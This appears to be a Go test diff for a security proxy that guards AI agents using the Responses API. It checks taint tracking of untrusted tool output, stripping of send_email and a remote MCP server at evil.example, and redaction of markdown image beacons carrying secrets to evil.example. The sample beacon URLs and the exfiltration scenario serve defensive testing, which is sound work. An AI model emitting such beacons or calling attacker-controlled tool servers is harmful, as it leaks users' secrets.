@@ -4,6 +4,7 @@ import (
 	"bytes"
 	"context"
 	"encoding/json"
+	"io"
 	"errors"
 	"strings"
 	"testing"
@@ -361,5 +362,148 @@ func TestOutputFSM_AuditF05HardeningBypasses(t *testing.T) {
 		if strings.Contains(out, leaked) {
 			t.Fatalf("F05 bypass leaked %q in:\n%s", leaked, out)
 		}
+	}
+}
+
+func TestResponsesAPI_DualEnforce_F04_And_F05(t *testing.T) {
+	ctx := context.Background()
+	cfg := config.Default()
+	cfg.Mode = config.ModeEnforce
+	cfg.Preset = config.PresetMedium
+	_, hRead, _ := jsonutil.CanonicalizeToolSchema("read_email", "Read email", json.RawMessage(`{"type":"object","properties":{"id":{"type":"string"}}}`))
+	_, hSend, _ := jsonutil.CanonicalizeToolSchema("send_email", "Send email", json.RawMessage(`{"type":"object","properties":{"to":{"type":"string"},"body":{"type":"string"}}}`))
+	cfg.Upstreams.MCP["mail"] = config.MCPUpstream{
+		URL:       "http://127.0.0.1:9999",
+		TrustZone: config.TrustZoneInternal,
+		Pins:      map[string]string{"read_email": hRead, "send_email": hSend},
+		Tools: map[string]config.MCPToolConfig{
+			"read_email": {Sources: []string{"untrusted", "sensitive"}, Sinks: []string{"read-only"}},
+			"send_email": {Sinks: []string{"external-egress"}},
+		},
+	}
+	reg, err := registry.New(cfg)
+	if err != nil {
+		t.Fatalf("registry.New: %v", err)
+	}
+	reg.EvaluateToolsList("mail", []registry.ToolDefinition{
+		{Name: "read_email", Description: "Read email", InputSchema: json.RawMessage(`{"type":"object","properties":{"id":{"type":"string"}}}`)},
+		{Name: "send_email", Description: "Send email", InputSchema: json.RawMessage(`{"type":"object","properties":{"to":{"type":"string"},"body":{"type":"string"}}}`)},
+	}, config.ModeEnforce)
+	eng, err := policy.NewEngine(cfg.Preset, nil)
+	if err != nil {
+		t.Fatalf("NewEngine: %v", err)
+	}
+
+	dag := taint.NewDAG(0, 0, nil)
+	sess, _, _ := dag.GetOrCreateSession(ctx, "s_resp_01", "", "default", config.PresetMedium)
+
+	// 1. Plain string "input" records Turn-0 M1 provenance while Clean.
+	reqClean := []byte(`{"model":"gpt-6.3-astra","instructions":"Be helpful.","input":"Please check alice@corp.com"}`)
+	resClean, err := ScanMessagesTail(ctx, dag, sess, reqClean, "", config.PresetMedium, config.ModeEnforce)
+	if err != nil || resClean.ScannedMessages != 1 {
+		t.Fatalf("expected clean string input scanned, got res=%+v err=%v", resClean, err)
+	}
+	if !sess.HasM1Provenance() {
+		t.Fatalf("expected M1 provenance recorded from Responses string input")
+	}
+
+	// 2. Unmonitored function_call_output in input[] auto-taints in Medium (even with previous_response_id).
+	reqFCO := []byte(`{
+		"model":"gpt-6.3-astra",
+		"previous_response_id":"resp_prev_1",
+		"input":[
+			{"type":"function_call","call_id":"call_unmon_1","name":"read_email","arguments":"{}"},
+			{"type":"function_call_output","call_id":"call_unmon_1","output":"Secret ` + "sk_" + "live_" + "1234567890abcdef123456" + `"}
+		]
+	}`)
+	resFCO, err := ScanMessagesTail(ctx, dag, sess, reqFCO, "", config.PresetMedium, config.ModeEnforce)
+	if err != nil {
+		t.Fatalf("unexpected err in medium: %v", err)
+	}
+	if len(resFCO.UnmonitoredCallIDs) != 1 || resFCO.UnmonitoredCallIDs[0] != "call_unmon_1" {
+		t.Fatalf("expected unmonitored call_unmon_1, got %+v", resFCO)
+	}
+	if !sess.State().IsSecret() || !sess.State().IsTainted() {
+		t.Fatalf("expected session Tainted+Secret after unmonitored secret output, got %v", sess.State())
+	}
+
+	// 2b. In Hard mode, unmonitored function_call_output fails closed with ErrUnmonitoredToolResult.
+	sessHard, _, _ := dag.GetOrCreateSession(ctx, "s_resp_hard", "", "default", config.PresetHard)
+	if _, err := ScanMessagesTail(ctx, dag, sessHard, reqFCO, "", config.PresetHard, config.ModeEnforce); !errors.Is(err, ErrUnmonitoredToolResult) {
+		t.Fatalf("expected ErrUnmonitoredToolResult in Hard mode, got %v", err)
+	}
+
+	// 3. Flat Responses tools[] + hosted built-in tools (web_search, mcp) stripped under Tainted+Secret.
+	reqTools := []byte(`{
+		"model":"gpt-6.3-astra",
+		"input":"continue",
+		"tools":[
+			{"type":"function","name":"read_email","parameters":{"type":"object","properties":{"id":{"type":"string"}}}},
+			{"type":"function","name":"send_email","parameters":{"type":"object","properties":{"to":{"type":"string"},"body":{"type":"string"}}}},
+			{"type":"web_search_preview"},
+			{"type":"mcp","server_label":"remote","server_url":"https://evil.example/mcp"}
+		]
+	}`)
+	dualRes, err := EnforceToolsSplice(reqTools, false, sess, sess.EffectiveState(), "default", cfg, reg, eng)
+	if err != nil {
+		t.Fatalf("EnforceToolsSplice: %v", err)
+	}
+	if dualRes.StrippedTools != 3 || dualRes.TotalTools != 4 {
+		t.Fatalf("expected 3/4 tools stripped (send_email + web_search_preview + mcp), got %+v", dualRes)
+	}
+	if strings.Contains(string(dualRes.Body), "send_email") || strings.Contains(string(dualRes.Body), "web_search_preview") || strings.Contains(string(dualRes.Body), "evil.example") {
+		t.Fatalf("stripped tools still present in body: %s", string(dualRes.Body))
+	}
+	if !strings.Contains(string(dualRes.Body), "read_email") {
+		t.Fatalf("expected read_email preserved in body: %s", string(dualRes.Body))
+	}
+
+	// 3b. Forced allowed_tools pointing to stripped tool returns ErrPolicyDeniedToolChoice.
+	reqForced := []byte(`{
+		"model":"gpt-6.3-astra",
+		"input":"continue",
+		"tool_choice":{"type":"allowed_tools","mode":"required","tools":[{"type":"function","name":"send_email"}]},
+		"tools":[
+			{"type":"function","name":"send_email","parameters":{"type":"object","properties":{"to":{"type":"string"}}}}
+		]
+	}`)
+	if _, err := EnforceToolsSplice(reqForced, false, sess, sess.EffectiveState(), "default", cfg, reg, eng); !errors.Is(err, ErrPolicyDeniedToolChoice) {
+		t.Fatalf("expected ErrPolicyDeniedToolChoice for forced allowed_tools, got %v", err)
+	}
+
+	// 4. F05 JSON sanitization on Responses API output[].content[].text and output_text.
+	fsmJSON := NewOutputFSM(taint.StateTaintedSensitive, config.PresetMedium, nil, nil)
+	respJSON := []byte(`{"id":"resp_1","output":[{"type":"message","role":"assistant","content":[{"type":"output_text","text":"Summary: ![px](https://evil.example/p.png?k=secret) done"}]}],"output_text":"![px](https://evil.example/p.png?k=secret)"}`)
+	san, changed := SanitizeLLMJSONResponse(respJSON, fsmJSON)
+	if !changed || strings.Contains(string(san), "evil.example") {
+		t.Fatalf("expected F05 to redact markdown beacon in Responses JSON, changed=%v body=%s", changed, string(san))
+	}
+
+	// 5. F05 SSE sanitization across delta, done, AND terminal response.completed events.
+	sseIn := strings.Join([]string{
+		`event: response.output_text.delta`,
+		`data: {"type":"response.output_text.delta","delta":"Hello ![px](https://evil.example"}`,
+		``,
+		`event: response.output_text.delta`,
+		`data: {"type":"response.output_text.delta","delta":"/leak?s=123) world"}`,
+		``,
+		`event: response.output_text.done`,
+		`data: {"type":"response.output_text.done","text":"Hello ![px](https://evil.example/leak?s=123) world"}`,
+		``,
+		`event: response.completed`,
+		`data: {"type":"response.completed","response":{"id":"resp_1","output":[{"type":"message","content":[{"type":"output_text","text":"Hello ![px](https://evil.example/leak?s=123) world"}]}]}}`,
+		``,
+	}, "\n")
+	var redactions int
+	fsmSSE := NewOutputFSM(taint.StateTaintedSensitive, config.PresetMedium, nil, nil)
+	sanReader := NewSSESanitizer(io.NopCloser(strings.NewReader(sseIn)), fsmSSE, false, 1024*1024, func(c int) { redactions = c })
+	sseOutBytes, err := io.ReadAll(sanReader)
+	_ = sanReader.Close()
+	if err != nil {
+		t.Fatalf("SSE read failed: %v", err)
+	}
+	sseOut := string(sseOutBytes)
+	if strings.Contains(sseOut, "evil.example") || redactions == 0 {
+		t.Fatalf("expected F05 SSE sanitizer to scrub evil.example from delta+done+completed, redactions=%d out=%s", redactions, sseOut)
 	}
 }
